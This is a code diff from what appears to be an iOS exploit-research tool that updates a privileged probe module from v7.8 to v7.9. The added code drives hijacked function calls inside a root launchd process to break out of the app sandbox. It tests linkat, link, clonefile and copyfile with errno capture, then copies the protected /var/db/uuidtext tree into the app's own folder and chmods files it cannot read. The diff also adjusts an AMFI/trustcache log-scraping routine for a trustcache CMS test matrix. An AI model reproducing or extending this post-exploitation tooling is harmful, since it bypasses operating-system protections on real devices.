@@ -538,6 +538,21 @@ static uint64_t KPXT_LdFn(KPXTLd *ctx, const char *name) {
     return KPRTargetFn(KPRFnAddr(name), ctx->fnAdjust);
 }
 
+static int KPXT_LdReadErrno(KPXTLd *ctx, uint64_t errFn, uint64_t lseekFn, int32_t errFd, int localErrFd) {
+    if (!ctx || !ctx->s || !errFn || !lseekFn || errFd < 0 || localErrFd < 0) return -9999;
+    uint64_t ep = 0;
+    if (!KPRSessionCallQuiet(ctx->s, errFn, NULL, 0, NULL, 0, &ep) || !ep) return -9998;
+    uint64_t la[3] = { (uint64_t)(int64_t)errFd, 0, 0 };
+    uint64_t lr = 0;
+    if (!KPRSessionCallQuiet(ctx->s, lseekFn, la, 3, NULL, 0, &lr)) return -9997;
+    uint64_t wa[3] = { (uint64_t)(int64_t)errFd, ep, 4 };
+    uint64_t wr = 0;
+    if (!KPRSessionCallQuiet(ctx->s, ctx->writeFn, wa, 3, NULL, 0, &wr)) return -9996;
+    int32_t ev = -9995;
+    if (pread(localErrFd, &ev, 4, 0) != 4) return -9994;
+    return (int)ev;
+}
+
 static BOOL KPXT_LdOpenWriteClose(KPXTLd *ctx, uint64_t pathAddr, const uint8_t *bytes, size_t len,
                                   int mode, NSMutableString *ioReport, NSString **errOut) {
     uint64_t oa[3] = { pathAddr, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), (uint64_t)mode };
@@ -2749,15 +2764,20 @@ static void KPXT_TryEnumerateStoreObject(id store, NSString *label, id posDate, 
         SEL s = NSSelectorFromString(sn);
         if ([store respondsToSelector:s]) [sels addObject:sn];
     }
+    NSUInteger startMatches = matches.count;
+    CFAbsoluteTime budgetEnd = CFAbsoluteTimeGetCurrent() + 32.0;
+    id posFuture = KPXT_MakeStorePos(store, posDate, [NSDate dateWithTimeIntervalSinceNow:60.0]);
+    id pos15m = KPXT_MakeStorePos(store, posDate, [NSDate dateWithTimeIntervalSinceNow:-900.0]);
     for (NSString *sn in sels) {
         SEL esel = NSSelectorFromString(sn);
         NSArray *trySpecs = @[
-            @[[NSNull null], @1],
-            @[posDate ?: [NSNull null], @1],
+            @[posFuture ?: [NSNull null], @1],
             @[posLatest ?: [NSNull null], @1],
+            @[pos15m ?: [NSNull null], @0],
             @[[NSNull null], @0],
         ];
         for (NSArray *ts in trySpecs) {
+            if (CFAbsoluteTimeGetCurrent() > budgetEnd && matches.count > startMatches) break;
             id p0 = ts[0];
             id realP = [p0 isKindOfClass:NSNull.class] ? nil : p0;
             NSUInteger opts = [ts[1] unsignedIntegerValue];
@@ -2766,24 +2786,17 @@ static void KPXT_TryEnumerateStoreObject(id store, NSString *label, id posDate, 
                 [notes addObject:[NSString stringWithFormat:@"storeEnum %@ %@ opts=%lu pos=%p -> nil enum", label, sn, (unsigned long)opts, realP]];
                 continue;
             }
-            NSUInteger before = *ioTotalScanned;
-            CFAbsoluteTime dl = CFAbsoluteTimeGetCurrent() + 14.0;
+            CFAbsoluteTime dl = MIN(budgetEnd, CFAbsoluteTimeGetCurrent() + 14.0);
+            if (dl <= CFAbsoluteTimeGetCurrent()) dl = CFAbsoluteTimeGetCurrent() + 4.0;
             KPXT_RunNextObjEnumerator(en, "_convertEventProxyToEntry", dl, 400000, [NSString stringWithFormat:@"%@|%@|opts%lu", label, sn, (unsigned long)opts], matches, seenMsg, sampleMsgs, notes, ioTotalScanned);
-            if (*ioTotalScanned > before) return;
-        }
-    }
-    SEL esel2 = NSSelectorFromString(@"entriesEnumeratorAndReturnError:");
-    if ([store respondsToSelector:esel2]) {
-        NSEnumerator *en = KPXT_OpenStoreEnum(store, esel2, nil, 0, nil);
-        if (en) {
-            KPXT_RunNextObjEnumerator(en, "_convertEventProxyToEntry", CFAbsoluteTimeGetCurrent() + 8.0, 200000, [label stringByAppendingString:@"|defEnum"], matches, seenMsg, sampleMsgs, notes, ioTotalScanned);
+            if (matches.count > startMatches) return;
         }
     }
 }
 
 static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
     NSMutableString *report = [[NSMutableString alloc] init];
-    KPXT4SetDurableStage(@"v78_oslog_decode_begin");
+    KPXT4SetDurableStage(@"v79_oslog_decode_begin");
     NSString *archiveRoot = [docsDir stringByAppendingPathComponent:@"txm75.logarchive"];
     NSURL *archiveURL = [NSURL fileURLWithPath:archiveRoot isDirectory:YES];
 
@@ -2998,11 +3011,11 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
 
     (void)hOS; (void)hLS;
     NSString *allMatchStr = [matches componentsJoinedByString:@"\n"];
-    NSString *outPath = [docsDir stringByAppendingPathComponent:@"txm78_oslog_amfi.txt"];
+    NSString *outPath = [docsDir stringByAppendingPathComponent:@"txm79_oslog_amfi.txt"];
     BOOL savedM = [allMatchStr writeToFile:outPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
 
-    KPXT4Out(report, @"=== OSLogStore v7.8 summary matches=%lu scannedTotal=%lu elapsed=%.1fs saved=%d marker=%s ===",
-             (unsigned long)matches.count, (unsigned long)totalScanned, CFAbsoluteTimeGetCurrent() - tStart, savedM, "v78_oslog_saved");
+    KPXT4Out(report, @"=== OSLogStore v7.9 summary matches=%lu scannedTotal=%lu elapsed=%.1fs saved=%d marker=%s ===",
+             (unsigned long)matches.count, (unsigned long)totalScanned, CFAbsoluteTimeGetCurrent() - tStart, savedM, "v79_oslog_saved");
     NSUInteger shownNotes = 0, shownM = 0;
     for (NSString *n in notes) {
         if ([n hasPrefix:@"M "]) {
@@ -3025,7 +3038,7 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
         NSString *tailJ = joined.length > 20000 ? [joined substringFromIndex:joined.length - 20000] : joined;
         KPXT4Out(report, @"=== AMFI / trustcache decoded logd lines (tail) ===\n%@", tailJ);
     } else {
-        KPXT4Out(report, @"v7.8 produced 0 matched AMFI lines — see OS: notes above");
+        KPXT4Out(report, @"v7.9 produced 0 matched AMFI lines — see OS: notes above");
     }
     return report;
 }
@@ -3036,22 +3049,22 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
     self = [super init];
     if (self) {
         _identifier = @"root.txm.window_l4_oob";
-        _title = @"TXM ECDSA Window L<4 v7.8";
+        _title = @"TXM ECDSA Window L<4 v7.9";
         _subtitle = @"24A446 rootfs trustcache-carrier CMS matrix (no access gate) + console_ring AMFI capture.";
         _icon = @"exclamationmark.shield.fill";
         _section = KPTestSectionRoot;
         _excludedFromRunAll = YES;
         _lastRunPassed = NO;
-        _statusSummary = @"Not run (v7.8 full uuidtext hardlink)";
+        _statusSummary = @"Not run (v7.9 probed full uuidtext)";
     }
     return self;
 }
 
 - (NSString *)runReport {
     self.lastRunPassed = NO;
-    self.statusSummary = @"Running v7.8";
+    self.statusSummary = @"Running v7.9";
     NSMutableString *report = [NSMutableString string];
-    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v7.8 marker=%s ===\n", "txm6-v18"]];
+    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v7.9 marker=%s ===\n", "txm6-v18"]];
 
     NSString *docsDir = KPXT4DocumentsDir();
     NSString *stagePath = [docsDir stringByAppendingPathComponent:@"txm_bug_stage.txt"];
@@ -3588,7 +3601,7 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
                 }
             }
 
-            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V78_MATRIX_COMPLETE_NO_REBOOT" : @"V78_MATRIX_STOPPED_OR_BROKEN";
+            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V79_MATRIX_COMPLETE_NO_REBOOT" : @"V79_MATRIX_STOPPED_OR_BROKEN";
             self.lastRunPassed = (!ldBroken && cDone == cRuns.count);
             KPXT4Out(report, @"Summary: runs=%lu done=%lu spawnOK=%lu trig=%lu skip=%lu broken=%d", (unsigned long)cRuns.count, (unsigned long)cDone, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken);
             KPXT4Out(report, @"VERDICT: %@", verdict);
@@ -3596,10 +3609,10 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
                                   (unsigned long)cDone, (unsigned long)cRuns.count, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken];
             [KPLog.shared clearBreadcrumb];
             KPXT4Out(report, @"matrix done before session stop; console_ring drained after session+bulk teardown");
-            KPXT4SetDurableStage([NSString stringWithFormat:@"v78_module_completed verdict=%@", verdict]);
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v79_module_completed verdict=%@", verdict]);
 
             // Root launchd runs Apple `/usr/bin/log show` directly (outside app sandbox; AMFI logs live in logd via os_log)
-            KPXT4SetDurableStage(@"v78_archive_copy_begin");
+            KPXT4SetDurableStage(@"v79_archive_copy_begin");
             NSString *archiveRoot = [docsDir stringByAppendingPathComponent:@"txm75.logarchive"];
             NSFileManager *fm = NSFileManager.defaultManager;
             [fm removeItemAtPath:archiveRoot error:nil];
@@ -3663,7 +3676,8 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
                 }
             }
 
-            // Link ALL of uuidtext (00..FF + dsc) into archive root via launchd linkat() — 1 quiet session call per file.
+            // Probe linkat/link/clonefile/copyfile with exact errno, then copy/link all uuidtext with the best verified method.
+            dlopen("/usr/lib/libcopyfile.dylib", RTLD_NOW);
             NSString *uuRoot = @"/var/db/uuidtext";
             NSMutableString *ioUR = [[NSMutableString alloc] init];
             NSMutableDictionary<NSString *, NSNumber *> *uuRTmap = nil;
@@ -3688,43 +3702,173 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
             }
 
             uint64_t linkatFn = KPXT_LdFn(&ldCtx, "linkat");
+            uint64_t linkFn = KPXT_LdFn(&ldCtx, "link");
+            uint64_t cloneFn = KPXT_LdFn(&ldCtx, "clonefile");
+            uint64_t copyFn = KPXT_LdFn(&ldCtx, "copyfile");
+            uint64_t errFn = KPXT_LdFn(&ldCtx, "__error");
+            uint64_t lseekFn = KPXT_LdFn(&ldCtx, "lseek");
             uint64_t getdFn = KPXT_LdFn(&ldCtx, "getdirentries");
             uint64_t lOpenFn = ldCtx.openFn, lCloseFn = ldCtx.closeFn, lWriteFn = ldCtx.writeFn;
 
-            NSString *uuDumpPath = [docsDir stringByAppendingPathComponent:@"txm78_uu_dirents.bin"];
-            [[NSData data] writeToFile:uuDumpPath atomically:NO];
-            chmod(uuDumpPath.fileSystemRepresentation, 0644);
+            uint64_t cfCloneFlags = (1ULL << 24) | 8ULL | 2ULL;
+            uint64_t cfDataFlags = 8ULL | 2ULL;
+
             uint64_t pathA = ldCtx.bufBase + 0x10000;
             uint64_t pathB = ldCtx.bufBase + 0x11000;
             uint64_t dataSlot = ldCtx.bufBase + 0x30000;
             uint64_t basepSlot = ldCtx.bufBase + 0x10800;
-            uint64_t zero64 = 0;
-            KPRPlantBytes(&ls, ldCtx.setjmpFn, basepSlot, &zero64, 8, ioUR, "txm78.basep0");
 
-            int32_t dumpFd = -1;
+            NSString *uuDumpPath = [docsDir stringByAppendingPathComponent:@"txm79_uu_dirents.bin"];
+            [[NSData data] writeToFile:uuDumpPath atomically:NO];
+            chmod(uuDumpPath.fileSystemRepresentation, 0644);
+            NSString *errPath = [docsDir stringByAppendingPathComponent:@"txm79_errno.bin"];
+            [[NSData data] writeToFile:errPath atomically:NO];
+            chmod(errPath.fileSystemRepresentation, 0644);
+
+            int32_t dumpFd = -1, errFd = -1;
             if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, uuDumpPath.UTF8String)) {
-                uint64_t oa[3] = { pathB, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), 0644 };
-                uint64_t orv = 0;
+                uint64_t oa[3] = { pathB, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), 0644 }, orv = 0;
                 KPRSessionCallQuiet(&ls, lOpenFn, oa, 3, NULL, 0, &orv);
                 dumpFd = KPRRetInt32(orv);
             }
+            if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, errPath.UTF8String)) {
+                uint64_t oa[3] = { pathB, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), 0644 }, orv = 0;
+                KPRSessionCallQuiet(&ls, lOpenFn, oa, 3, NULL, 0, &orv);
+                errFd = KPRRetInt32(orv);
+            }
             int localDumpFd = open(uuDumpPath.fileSystemRepresentation, O_RDONLY);
-            size_t localDumpOff = 0;
+            int localErrFd = open(errPath.fileSystemRepresentation, O_RDONLY);
             uint8_t *uuDirentBuf = (uint8_t *)malloc(0x10000);
-            size_t useReclenOff = 4, useNameOff = 8;
-            BOOL uuLayoutChecked = NO;
+
+            NSString *probeSrcDir = nil, *probeSrcName = nil, *probeDstSub = nil;
+            for (NSString *sub in uuSeq) {
+                if ([sub isEqualToString:@"dsc"]) continue;
+                NSString *srcDir = [uuRoot stringByAppendingPathComponent:sub];
+                NSMutableString *ioPL = [[NSMutableString alloc] init];
+                NSMutableDictionary<NSString *, NSNumber *> *tm = nil;
+                NSString *nt = nil;
+                NSArray *fnames = KPXT_LdListDir(&ldCtx, srcDir, &tm, &nt, dirDump3, ioPL);
+                for (NSString *fn in fnames) {
+                    if ([fn hasPrefix:@"."]) continue;
+                    NSNumber *tp = tm[fn];
+                    if (tp && [tp unsignedIntValue] == 4) continue;
+                    probeSrcDir = srcDir; probeSrcName = fn; probeDstSub = sub;
+                    break;
+                }
+                if (probeSrcName) break;
+            }
+
+            NSUInteger uuMethod = 0;
+            uint64_t uuMethodFlags = cfDataFlags;
+            NSString *probeSrcFull = probeSrcDir ? [probeSrcDir stringByAppendingPathComponent:probeSrcName] : nil;
+            NSString *probeDir = [docsDir stringByAppendingPathComponent:@"txm79_probe_out"];
+            [fm createDirectoryAtPath:probeDir withIntermediateDirectories:YES attributes:@{NSFilePosixPermissions: @(0755)} error:nil];
+
+            int64_t probeSrcSize = -1;
+            if (probeSrcFull) {
+                uint64_t qr = 0;
+                if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathA, probeSrcFull.UTF8String)) {
+                    uint64_t oa[3] = { pathA, 0, 0 };
+                    KPRSessionCallQuiet(&ls, lOpenFn, oa, 3, NULL, 0, &qr);
+                    int32_t fsfd = KPRRetInt32(qr);
+                    if (fsfd >= 0 && lseekFn) {
+                        uint64_t sa[3] = { (uint64_t)(int64_t)fsfd, 0, 2 }, sr = 0;
+                        if (KPRSessionCallQuiet(&ls, lseekFn, sa, 3, NULL, 0, &sr)) probeSrcSize = (int64_t)sr;
+                        uint64_t ca[1] = { (uint64_t)(int64_t)fsfd }, cr = 0;
+                        KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr);
+                    }
+                }
+            }
+
+            struct { const char *tag; int kind; } probes[5] = {
+                { "linkat", 0 },
+                { "clonefile", 1 },
+                { "copyfile_CLONE_DATA_STAT", 2 },
+                { "copyfile_DATA_STAT", 3 },
+                { "link", 4 },
+            };
+            for (int pi = 0; pi < 5; pi++) {
+                int kind = probes[pi].kind;
+                if (kind == 0 && !linkatFn) continue;
+                if (kind == 4 && !linkFn) continue;
+                if (kind == 1 && !cloneFn) continue;
+                if ((kind == 2 || kind == 3) && !copyFn) continue;
+                NSString *pdst = [probeDir stringByAppendingPathComponent:[NSString stringWithFormat:@"p_%d.bin", kind]];
+                [fm removeItemAtPath:pdst error:nil];
+                uint64_t retV = 0, qr = 0;
+                BOOL callOK = NO;
+                if (probeSrcFull && probeDstSub) {
+                    if (kind == 0) {
+                        NSString *pSubDir = [probeDir stringByAppendingPathComponent:probeDstSub];
+                        [fm createDirectoryAtPath:pSubDir withIntermediateDirectories:YES attributes:@{NSFilePosixPermissions: @(0755)} error:nil];
+                        int32_t sfd = -1, dfd = -1;
+                        if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathA, probeSrcDir.UTF8String)) {
+                            uint64_t oa[3] = { pathA, 0, 0 };
+                            KPRSessionCallQuiet(&ls, lOpenFn, oa, 3, NULL, 0, &qr);
+                            sfd = KPRRetInt32(qr);
+                        }
+                        if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, pSubDir.UTF8String)) {
+                            uint64_t oa2[3] = { pathB, 0, 0 };
+                            KPRSessionCallQuiet(&ls, lOpenFn, oa2, 3, NULL, 0, &qr);
+                            dfd = KPRRetInt32(qr);
+                        }
+                        if (sfd >= 0 && dfd >= 0 && KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathA + 0x400, probeSrcName.UTF8String)) {
+                            uint64_t la[5] = { (uint64_t)(int64_t)sfd, pathA + 0x400, (uint64_t)(int64_t)dfd, pathA + 0x400, 0 };
+                            callOK = KPRSessionCallQuiet(&ls, linkatFn, la, 5, NULL, 0, &retV);
+                            pdst = [pSubDir stringByAppendingPathComponent:probeSrcName];
+                        }
+                        if (sfd >= 0) { uint64_t ca[1] = {(uint64_t)(int64_t)sfd}, cr = 0; KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr); }
+                        if (dfd >= 0) { uint64_t ca[1] = {(uint64_t)(int64_t)dfd}, cr = 0; KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr); }
+                    } else {
+                        BOOL p1 = KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathA, probeSrcFull.UTF8String);
+                        BOOL p2 = KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, pdst.UTF8String);
+                        if (p1 && p2) {
+                            if (kind == 4) {
+                                uint64_t la[2] = { pathA, pathB };
+                                callOK = KPRSessionCallQuiet(&ls, linkFn, la, 2, NULL, 0, &retV);
+                            } else if (kind == 1) {
+                                uint64_t la[3] = { pathA, pathB, 0 };
+                                callOK = KPRSessionCallQuiet(&ls, cloneFn, la, 3, NULL, 0, &retV);
+                            } else {
+                                uint64_t fl = (kind == 2) ? cfCloneFlags : cfDataFlags;
+                                uint64_t ca[4] = { pathA, pathB, 0, fl };
+                                callOK = KPRSessionCallQuiet(&ls, copyFn, ca, 4, NULL, 0, &retV);
+                            }
+                        }
+                    }
+                }
+                int ev = KPXT_LdReadErrno(&ldCtx, errFn, lseekFn, errFd, localErrFd);
+                int32_t ri = KPRRetInt32(retV);
+                BOOL dstEx = [fm fileExistsAtPath:pdst];
+                unsigned long long dstSz = 0;
+                if (dstEx) dstSz = [(NSNumber *)[[fm attributesOfItemAtPath:pdst error:nil] objectForKey:NSFileSize] unsignedLongLongValue];
+                int afd = open(pdst.fileSystemRepresentation, O_RDONLY);
+                BOOL appRead = afd >= 0;
+                if (afd >= 0) close(afd);
+                BOOL sizeMatch = (probeSrcSize >= 0 && (int64_t)dstSz == probeSrcSize && ri == 0 && callOK);
+                KPXT4Out(report, @"uuProbe %s marker=%s callOK=%d ret=%d errno=%d dstEx=%d dstSz=%llu srcSz=%lld sizeMatch=%d appRead=%d",
+                         probes[pi].tag, "txm79-uu-full", callOK, (int)ri, ev, dstEx, dstSz, probeSrcSize, sizeMatch, appRead);
+                if (sizeMatch && kind != 0 && uuMethod == 0) {
+                    uuMethod = (NSUInteger)kind;
+                    uuMethodFlags = (kind == 2) ? cfCloneFlags : cfDataFlags;
+                }
+            }
+            [fm removeItemAtPath:probeDir error:nil];
+            KPXT4Out(report, @"uuProbe chosen method=%lu flags=%llu (1=clonefile 2=copyCLONE 3=copyDATA 4=link)", (unsigned long)uuMethod, (unsigned long long)uuMethodFlags);
 
             CFAbsoluteTime uuT0 = CFAbsoluteTimeGetCurrent();
-            double uuLinkMaxSec = 70.0;
-            NSUInteger uuDirsDone = 0, uuDirsFailed = 0, uuLinkOK = 0, uuLinkFail = 0, uuSkipDirEnt = 0, uuBadRec = 0;
-            NSUInteger uuTimeUp = 0;
+            double uuCopyMaxSec = 85.0;
+            NSUInteger uuDirsDone = 0, uuDirsFailed = 0, uuOK = 0, uuFail = 0, uuSkipDirEnt = 0, uuBadRec = 0, uuFallbackOK = 0, uuTimeUp = 0;
+            size_t localDumpOff = 0;
+            size_t useReclenOff = 4, useNameOff = 8;
+            BOOL uuLayoutChecked = NO;
             NSMutableString *uuFailSamples = [NSMutableString string];
             NSMutableString *uuDscLog = [NSMutableString string];
 
             @try {
                 for (NSString *sub in uuSeq) {
-                    if (!ls.havePending || !uuDirentBuf || dumpFd < 0 || localDumpFd < 0) break;
-                    if (CFAbsoluteTimeGetCurrent() - uuT0 > uuLinkMaxSec) { uuTimeUp = 1; break; }
+                    if (!ls.havePending || !uuDirentBuf || dumpFd < 0 || localDumpFd < 0 || uuMethod == 0) break;
+                    if (CFAbsoluteTimeGetCurrent() - uuT0 > uuCopyMaxSec) { uuTimeUp = 1; break; }
 
                     NSString *srcDir = [uuRoot stringByAppendingPathComponent:sub];
                     NSString *dstD = [archiveRoot stringByAppendingPathComponent:sub];
@@ -3736,11 +3880,13 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
                         uint64_t oa[3] = { pathA, 0, 0 };
                         if (KPRSessionCallQuiet(&ls, lOpenFn, oa, 3, NULL, 0, &qr)) sfd = KPRRetInt32(qr);
                     }
-                    if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, dstD.UTF8String)) {
-                        uint64_t oa2[3] = { pathB, 0, 0 };
-                        if (KPRSessionCallQuiet(&ls, lOpenFn, oa2, 3, NULL, 0, &qr)) dfd = KPRRetInt32(qr);
+                    if (uuMethod == 4) {
+                        if (KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, dstD.UTF8String)) {
+                            uint64_t oa2[3] = { pathB, 0, 0 };
+                            if (KPRSessionCallQuiet(&ls, lOpenFn, oa2, 3, NULL, 0, &qr)) dfd = KPRRetInt32(qr);
+                        }
                     }
-                    if (sfd < 0 || dfd < 0 || !getdFn || !linkatFn) {
+                    if (sfd < 0 || (uuMethod == 4 && dfd < 0) || !getdFn) {
                         uuDirsFailed++;
                         if (sfd >= 0) { uint64_t ca[1] = {(uint64_t)(int64_t)sfd}, cr = 0; KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr); }
                         if (dfd >= 0) { uint64_t ca[1] = {(uint64_t)(int64_t)dfd}, cr = 0; KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr); }
@@ -3807,53 +3953,117 @@ static NSString *KPXT7RunOSLogPostBlock(NSString *docsDir) {
                                 if (dtype == 4) {
                                     uuSkipDirEnt++;
                                 } else if (cname[0] != '.') {
-                                    uint64_t namePtr = dataSlot + off + useNameOff;
-                                    uint64_t la[5] = { (uint64_t)(int64_t)sfd, namePtr, (uint64_t)(int64_t)dfd, namePtr, 0 };
-                                    uint64_t lr = 0;
-                                    BOOL lClean = KPRSessionCallQuiet(&ls, linkatFn, la, 5, NULL, 0, &lr);
-                                    if (lClean && KPRRetInt32(lr) == 0) {
-                                        uuLinkOK++;
-                                        if ([sub isEqualToString:@"dsc"]) {
-                                            NSString *fnS = [[NSString alloc] initWithBytes:cname length:useN encoding:NSUTF8StringEncoding] ?: @"?";
-                                            if (uuDscLog.length < 4000) [uuDscLog appendFormat:@"dsc/%@ OK; ", fnS];
+                                    NSString *fnS = [[NSString alloc] initWithBytes:cname length:useN encoding:NSUTF8StringEncoding] ?: @"?";
+                                    NSString *sp = [srcDir stringByAppendingPathComponent:fnS];
+                                    NSString *dp = [dstD stringByAppendingPathComponent:fnS];
+                                    uint64_t retV = 0;
+                                    BOOL cleanCall = NO;
+                                    BOOL planted = KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathA, sp.UTF8String) &&
+                                                   KPRPlantStringQuiet(&ls, ldCtx.setjmpFn, pathB, dp.UTF8String);
+                                    if (planted) {
+                                        if (uuMethod == 1 && cloneFn) {
+                                            uint64_t la[3] = { pathA, pathB, 0 };
+                                            cleanCall = KPRSessionCallQuiet(&ls, cloneFn, la, 3, NULL, 0, &retV);
+                                        } else if ((uuMethod == 2 || uuMethod == 3) && copyFn) {
+                                            uint64_t ca[4] = { pathA, pathB, 0, uuMethodFlags };
+                                            cleanCall = KPRSessionCallQuiet(&ls, copyFn, ca, 4, NULL, 0, &retV);
+                                        } else if (uuMethod == 4) {
+                                            uint64_t la[2] = { pathA, pathB };
+                                            cleanCall = KPRSessionCallQuiet(&ls, linkFn, la, 2, NULL, 0, &retV);
+                                        }
+                                    }
+                                    if (cleanCall && KPRRetInt32(retV) == 0) {
+                                        uuOK++;
+                                        if ([sub isEqualToString:@"dsc"] && uuDscLog.length < 3000) {
+                                            [uuDscLog appendFormat:@"dsc/%@ OK; ", fnS];
                                         }
                                     } else {
-                                        uuLinkFail++;
-                                        if (uuFailSamples.length < 1500) {
-                                            NSString *fnS = [[NSString alloc] initWithBytes:cname length:useN encoding:NSUTF8StringEncoding] ?: @"?";
-                                            [uuFailSamples appendFormat:@"%@/%@ ret=%d clean=%d; ", sub, fnS, (int)KPRRetInt32(lr), lClean];
+                                        BOOL fbDone = NO;
+                                        if (copyFn && planted && uuMethod != 3) {
+                                            uint64_t ca[4] = { pathA, pathB, 0, cfDataFlags };
+                                            uint64_t fr = 0;
+                                            if (KPRSessionCallQuiet(&ls, copyFn, ca, 4, NULL, 0, &fr) && KPRRetInt32(fr) == 0) {
+                                                fbDone = YES;
+                                                uuFallbackOK++;
+                                            }
+                                        }
+                                        if (!fbDone) {
+                                            uuFail++;
+                                            if (uuFailSamples.length < 1200) {
+                                                [uuFailSamples appendFormat:@"%@/%@ ret=%d clean=%d m=%lu; ", sub, fnS, (int)KPRRetInt32(retV), cleanCall, (unsigned long)uuMethod];
+                                            }
+                                        }
+                                    }
+                                    if ([fm fileExistsAtPath:dp]) {
+                                        int rfd = open(dp.fileSystemRepresentation, O_RDONLY);
+                                        if (rfd >= 0) close(rfd);
+                                        else if (ldCtx.chmodFn) {
+                                            uint64_t cha[2] = { pathB, 0644 }, chr = 0;
+                                            KPRSessionCallQuiet(&ls, ldCtx.chmodFn, cha, 2, NULL, 0, &chr);
                                         }
                                     }
                                 }
                             }
                             off += reclen;
                             if ((++entriesSinceClock & 0x3F) == 0) {
-                                if (CFAbsoluteTimeGetCurrent() - uuT0 > uuLinkMaxSec || !ls.havePending) { uuTimeUp = 1; break; }
+                                if (CFAbsoluteTimeGetCurrent() - uuT0 > uuCopyMaxSec || !ls.havePending) { uuTimeUp = 1; break; }
                             }
                         }
                     }
                     {
                         uint64_t c1[1] = {(uint64_t)(int64_t)sfd}, cr1 = 0;
-                        uint64_t c2[1] = {(uint64_t)(int64_t)dfd}, cr2 = 0;
                         KPRSessionCallQuiet(&ls, lCloseFn, c1, 1, NULL, 0, &cr1);
-                        KPRSessionCallQuiet(&ls, lCloseFn, c2, 1, NULL, 0, &cr2);
+                        if (dfd >= 0) { uint64_t c2[1] = {(uint64_t)(int64_t)dfd}, cr2 = 0; KPRSessionCallQuiet(&ls, lCloseFn, c2, 1, NULL, 0, &cr2); }
                     }
                     uuDirsDone++;
                 }
             } @finally {
                 if (dumpFd >= 0) { uint64_t ca[1] = {(uint64_t)(int64_t)dumpFd}, cr = 0; KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr); }
+                if (errFd >= 0) { uint64_t ca[1] = {(uint64_t)(int64_t)errFd}, cr = 0; KPRSessionCallQuiet(&ls, lCloseFn, ca, 1, NULL, 0, &cr); }
                 if (localDumpFd >= 0) close(localDumpFd);
+                if (localErrFd >= 0) close(localErrFd);
                 if (uuDirentBuf) free(uuDirentBuf);
             }
             unlink(uuDumpPath.fileSystemRepresentation);
+            unlink(errPath.fileSystemRepresentation);
 
-            KPXT4Out(report, @"uuLink v7.8 summary marker=%s dirsSeq=%lu dirsDone=%lu dirsFail=%lu linkOK=%lu linkFail=%lu skipSubdirs=%lu badRec=%lu timeUp=%lu elapsed=%.1fs pending=%d",
-                     "txm78-linkat", (unsigned long)uuSeq.count, (unsigned long)uuDirsDone, (unsigned long)uuDirsFailed,
-                     (unsigned long)uuLinkOK, (unsigned long)uuLinkFail, (unsigned long)uuSkipDirEnt, (unsigned long)uuBadRec,
+            KPXT4Out(report, @"uuFull v7.9 summary marker=%s method=%lu dirsSeq=%lu dirsDone=%lu dirsFail=%lu ok=%lu fallbackOK=%lu fail=%lu badRec=%lu timeUp=%lu elapsed=%.1fs pending=%d",
+                     "txm79-uu-full", (unsigned long)uuMethod, (unsigned long)uuSeq.count, (unsigned long)uuDirsDone, (unsigned long)uuDirsFailed,
+                     (unsigned long)uuOK, (unsigned long)uuFallbackOK, (unsigned long)uuFail, (unsigned long)uuBadRec,
                      (unsigned long)uuTimeUp, CFAbsoluteTimeGetCurrent() - uuT0, ls.havePending);
-            KPXT4Out(report, @"uuLink dsc linked: %@", uuDscLog.length ? uuDscLog : @"<none>");
-            if (uuFailSamples.length) KPXT4Out(report, @"uuLink failures sample: %@", uuFailSamples);
-            KPXT4Out(report, @"uuidtext root list note={%@} rootCount=%lu", uuRNote, (unsigned long)uuRootNms.count);
+            KPXT4Out(report, @"uuFull dsc done: %@", uuDscLog.length ? uuDscLog : @"<none>");
+            if (uuFailSamples.length) KPXT4Out(report, @"uuFull failures sample: %@", uuFailSamples);
+
+            {
+                NSUInteger hexFilesTotal = 0, hexDirsNonEmpty = 0;
+                unsigned long long hexBytesTotal = 0;
+                for (NSString *sub in orderedUuDirs) {
+                    if ([sub isEqualToString:@"dsc"] || [sub isEqualToString:@"dsc1"]) continue;
+                    NSString *dd = [archiveRoot stringByAppendingPathComponent:sub];
+                    NSArray *fl = [fm contentsOfDirectoryAtPath:dd error:nil];
+                    if (fl.count) hexDirsNonEmpty++;
+                    for (NSString *fn in fl) {
+                        if ([fn hasPrefix:@"."]) continue;
